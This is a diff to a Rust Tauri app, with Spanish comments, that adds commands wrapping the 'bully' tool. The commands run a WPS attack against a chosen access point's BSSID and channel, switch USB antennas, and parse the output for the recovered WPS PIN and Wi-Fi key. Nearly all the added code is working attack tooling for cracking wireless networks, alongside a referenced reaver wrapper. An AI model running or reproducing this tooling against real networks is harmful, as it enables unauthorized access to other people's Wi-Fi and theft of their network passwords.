@@ -456,7 +456,7 @@ fn parse_iw_scan(text: &str) -> Vec<LinuxNetwork> {
         if t.starts_with("WPS:") {
             c.wps_active = true;
             if let Some(v) = t.split("Version:").nth(1) {
-                c.wps_version = v.trim().split_whitespace().next().unwrap_or("").to_string();
+                c.wps_version = v.split_whitespace().next().unwrap_or("").to_string();
             }
             continue;
         }
@@ -466,7 +466,7 @@ fn parse_iw_scan(text: &str) -> Vec<LinuxNetwork> {
             }
             if t.starts_with('*') {
                 if let Some(v) = t.strip_prefix("* Version:") {
-                    c.wps_version = v.trim().split_whitespace().next().unwrap_or("").to_string();
+                    c.wps_version = v.split_whitespace().next().unwrap_or("").to_string();
                 } else if t.contains("Wi-Fi Protected Setup State:") {
                     c.wps_known = true;
                 } else if t.contains("AP setup locked: 0x01") {
@@ -1065,6 +1065,181 @@ pub async fn linux_reaver(
         .await
         .unwrap_or_else(|_| LinuxReaverResult { message: "join error".into(), ..Default::default() })
 }
+
+
+#[derive(Serialize, Default)]
+pub struct LinuxBullyResult {
+    pub success: bool,
+    pub pin: Option<String>,
+    pub psk: Option<String>,
+    pub message: String,
+    pub output: String,
+}
+
+/// Extrae PIN/PSK de la salida de bully (líneas `Pin is '...'` / `Key is '...'`).
+fn parse_bully_output(text: &str) -> (Option<String>, Option<String>) {
+    let mut pin = None;
+    let mut psk = None;
+    for line in text.lines() {
+        let t = line.trim();
+        if let Some(v) = t.split("Pin is").nth(1) {
+            let v = v.trim().trim_matches('\'').split_whitespace().next().unwrap_or("").trim_matches('\'');
+            if v.len() >= 7 && v.chars().all(|c| c.is_ascii_digit()) {
+                pin = Some(v.to_string());
+            }
+        }
+        if let Some(v) = t.split("Key is").nth(1) {
+            let v = v.trim().trim_matches('\'').to_string();
+            if !v.is_empty() {
+                psk = Some(v);
+            }
+        }
+    }
+    (pin, psk)
+}
+
+fn bully_blocking(bssid: String, channel: u8, pin: Option<String>, _pixie: bool, seconds: u64) -> LinuxBullyResult {
+    let bssid = bssid.trim().to_lowercase();
+    if !valid_mac(&bssid) {
+        return LinuxBullyResult { message: "❌ BSSID inválido".into(), ..Default::default() };
+    }
+    let secs = seconds.clamp(20, 300);
+    let pin_arg = match pin.as_deref().map(|s| s.trim()).filter(|s| !s.is_empty()) {
+        Some(p) if (7..=8).contains(&p.len()) && p.chars().all(|c| c.is_ascii_digit()) => format!("-p {p} "),
+        Some(p) => return LinuxBullyResult { message: format!("❌ PIN inválido: {p}"), ..Default::default() },
+        None => String::new(),
+    };
+    // bully no tiene un flag "-K 1" equivalente a reaver; el parámetro `pixie`
+    // se acepta por consistencia de API, pero bully ejecuta su ataque WPS online.
+    let ch_arg = if channel == 0 { String::new() } else { format!("-c {channel} ") };
+    let chan_set = if channel == 0 {
+        String::new()
+    } else {
+        format!("iw dev \"$iface\" set channel {channel} 2>/dev/null; ")
+    };
+    let busid = match antenna_busid() {
+        Ok(b) => b,
+        Err(e) => return LinuxBullyResult { message: format!("❌ {e}"), ..Default::default() },
+    };
+    let (cancel_file, cancel_wsl) = linux_cancel_paths();
+    let _ = std::fs::remove_file(&cancel_file);
+    let script = format!(
+        "{}{}{}timeout {secs} bully -i \"$iface\" -b {bssid} {ch_arg}{pin_arg}-vvv 2>&1 & bpid=$!; \
+         while kill -0 $bpid 2>/dev/null; do \
+           if [ -f '{cancel_wsl}' ]; then kill $bpid 2>/dev/null; echo BULLY_CANCELADO; break; fi; \
+           sleep 1; \
+         done; \
+         wait $bpid 2>/dev/null; {}",
+        attach_and_iface(&busid),
+        SET_MONITOR_MAC,
+        chan_set,
+        detach_script(&busid)
+    );
+    match run_script(&script) {
+        Ok(out) => {
+            if out.contains("SIN_ANTENA") {
+                return LinuxBullyResult {
+                    message: sin_antena_message(&out),
+                    output: out.clone(),
+                    ..Default::default()
+                };
+            }
+            let cancelled = out.contains("BULLY_CANCELADO");
+            let (pin, psk) = parse_bully_output(&out);
+            let success = pin.is_some() || psk.is_some();
+            if out.contains("pcap_activate status -5") || out.contains("No such device exists") {
+                let iface = out
+                    .lines()
+                    .find(|l| l.contains("LINUX_IFACE="))
+                    .unwrap_or("(sin LINUX_IFACE)");
+                return LinuxBullyResult {
+                    message: format!(
+                        "❌ La antena no expone interfaz para pcap (pcap_activate -5). {iface} \
+                         Revisa «Estado motor Linux» y vuelve a adjuntar; si persiste, el driver/firmware \
+                         no creó la interfaz en modo monitor."
+                    ),
+                    ..Default::default()
+                };
+            }
+            let mut message = if let Some(k) = &psk {
+                format!("✅ Clave recuperada: {k}{}", pin.as_ref().map(|p| format!(" (PIN {p})")).unwrap_or_default())
+            } else if let Some(p) = &pin {
+                format!("🔑 PIN recuperado: {p} (sin clave de red en la salida)")
+            } else if cancelled {
+                "⏹ bully cancelado por el usuario (Detener).".into()
+            } else {
+                format!("⚠️ bully sin PIN/clave en {secs}s (ver salida)")
+            };
+            if !success && channel > 14 {
+                message.push_str(" Nota: 5 GHz con AIC no asocia en este build (TX de assoc). Para bully 2,4 usa RT73.");
+            }
+            LinuxBullyResult { success, pin, psk, message, output: out }
+        }
+        Err(e) => LinuxBullyResult { message: e, ..Default::default() },
+    }
+}
+
+/// 1.0.154: ejecuta bully con una antena concreta sin cambiar el selector global.
+pub fn linux_bully_antenna(
+    bssid: String,
+    channel: u8,
+    antenna_id: String,
+    pin: Option<String>,
+    pixie: bool,
+    seconds: u64,
+) -> LinuxBullyResult {
+    let prev = LINUX_ANTENNA.lock().ok().and_then(|g| g.clone());
+    if let Err(e) = linux_set_antenna(antenna_id) {
+        return LinuxBullyResult { message: format!("❌ {e}"), ..Default::default() };
+    }
+    let r = bully_blocking(bssid, channel, pin, pixie, seconds);
+    if let Ok(mut g) = LINUX_ANTENNA.lock() {
+        *g = prev;
+    }
+    r
+}
+
+/// 1.0.154: 2,4 GHz usa RT73; 5 GHz usa AIC.
+fn choose_bully_antenna(channel: u8) -> &'static str {
+    if channel <= 14 { "148f:2573" } else { "a69c:8d83" }
+}
+
+/// Ataque WPS con bully en Linux (acotado por `seconds`, 20-300 s).
+#[command]
+pub async fn linux_bully_auto(
+    bssid: String,
+    channel: u8,
+    pin: Option<String>,
+    pixie: Option<bool>,
+    seconds: Option<u64>,
+) -> LinuxBullyResult {
+    let antenna = choose_bully_antenna(channel);
+    linux_bully_antenna(
+        bssid,
+        channel,
+        antenna.to_string(),
+        pin,
+        pixie.unwrap_or(false),
+        seconds.unwrap_or(90),
+    )
+}
+
+/// Ataque WPS con bully en Linux (acotado por `seconds`, 20-300 s).
+#[command]
+pub async fn linux_bully(
+    bssid: String,
+    channel: u8,
+    pin: Option<String>,
+    pixie: Option<bool>,
+    seconds: Option<u64>,
+) -> LinuxBullyResult {
+    let pixie = pixie.unwrap_or(false);
+    let secs = seconds.unwrap_or(90);
+    tauri::async_runtime::spawn_blocking(move || bully_blocking(bssid, channel, pin, pixie, secs))
+        .await
+        .unwrap_or_else(|_| LinuxBullyResult { message: "join error".into(), ..Default::default() })
+}
+
 
 
 #[derive(Serialize, Default)]
